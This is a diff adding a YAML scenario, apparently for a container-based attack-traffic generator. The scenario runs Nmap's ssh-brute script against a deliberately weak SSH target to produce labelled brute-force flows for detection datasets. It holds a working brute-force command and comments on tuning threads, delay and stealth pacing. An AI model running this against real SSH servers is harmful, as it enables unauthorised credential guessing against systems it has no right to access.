@@ -1,0 +1,64 @@
+type: single-target
+# SSH brute-force with Nmap's NSE `ssh-brute` script. This runs the brute force THROUGH Nmap's scan
+# engine (libssh2 under Nmap's own connection/timing model), so despite sharing a project with
+# ncrack it produces a completely different flow fingerprint from ncrack's dedicated engine. The
+# `instrumentisto/nmap` image is Alpine-based and ships the full NSE script set with an nmap built
+# against libssh2 (required by ssh-brute), so no runtime install is needed. We hand ssh-brute a
+# single-user userdb (root) and the tiny passdb whose last entry is the real password ("root").
+# `brute.firstonly=true` stops after the first valid credential is found. Nmap exits 0 once the
+# scan completes -> ConCap marks the scenario successful and runs flow extraction (no `partial-`
+# artifacts). No dedicated quit-on-success flag is needed the way hydra/medusa/ncrack use `-f`.
+attacker:
+  name: nmap
+  image: instrumentisto/nmap:latest
+  # Wordlist knobs (in the awk below): N = number of password guesses generated; K = which line
+  # holds the real password ("root"), so the tool cracks at attempt K. Set K > N to never crack.
+  atkCommand: >-
+    printf 'root\n' > /tmp/u.txt &&
+    awk -v n=50 -v k=20 'BEGIN{for(i=1;i<=n;i++){if(i==k)print "root";else printf "pw%06d\n",i}}' > /tmp/wl.txt &&
+    nmap -p22 --script ssh-brute
+    --script-args userdb=/tmp/u.txt,passdb=/tmp/wl.txt,ssh-brute.timeout=999s,brute.threads=4,brute.delay=0,brute.firstonly=true
+    "$TARGET_IP"
+  # atkTime omitted on purpose: the scan self-terminates and exits 0. With a LARGE passdb add e.g.
+  # `atkTime: 300s` -- but ConCap prepends `timeout <atkTime>` which only binds the FIRST command in
+  # the `&&` chain; to hard-cap the brute force itself, wrap the whole command in `sh -c "..."`.
+  #
+  # ---- TUNING KNOBS (documented; not applied here) ----
+  #   These go into `--script-args` (comma-separated with the userdb/passdb args); nmap timing is a
+  #   separate `-T` flag.
+  #   Concurrency / threads: `brute.threads=N` = parallel guessing workers.
+  #   Inter-attempt delay / timing (stealth): `brute.delay=<secs>` = pause between guesses;
+  #     `brute.retries=N`; `ssh-brute.timeout=<secs>`; global `-T0`..`-T5` set nmap's overall pacing.
+  #   Search behavior: `brute.firstonly=true` (stop after first hit; set here), `brute.mode=user|pass|creds`.
+  #   Connection reuse / persistence: ssh-brute (libssh2) ALREADY makes multiple auth attempts per
+  #     TCP connection by default (reuses the connection up to the server's MaxAuthTries), so it is
+  #     inherently "persistent" -- unlike the fresh-connection-per-guess tools. There is no client
+  #     knob to disable this; reuse is bounded target-side by sshd's MaxAuthTries.
+  cpuRequest: 300m
+  memRequest: 512Mi
+target:
+  name: sshd
+  image: rastasheep/ubuntu-sshd:18.04   # OpenSSH on port 22; root password is "root"
+  cpuRequest: 200m
+  memRequest: 256Mi
+  startupProbe:
+    tcpSocket:
+      port: 22
+    initialDelaySeconds: 3
+    periodSeconds: 3
+    failureThreshold: 20
+network:
+  bandwidth: 100mbit
+  queueSize: 100ms
+  limit: 10000
+  delay: 0ms
+  jitter: 0ms
+  distribution: normal
+  loss: 0%
+  corrupt: 0%
+  duplicate: 0%
+  seed: "0"
+labels:
+  label: 1
+  category: "brute-force"
+  subcategory: "ssh-nmap-nse"
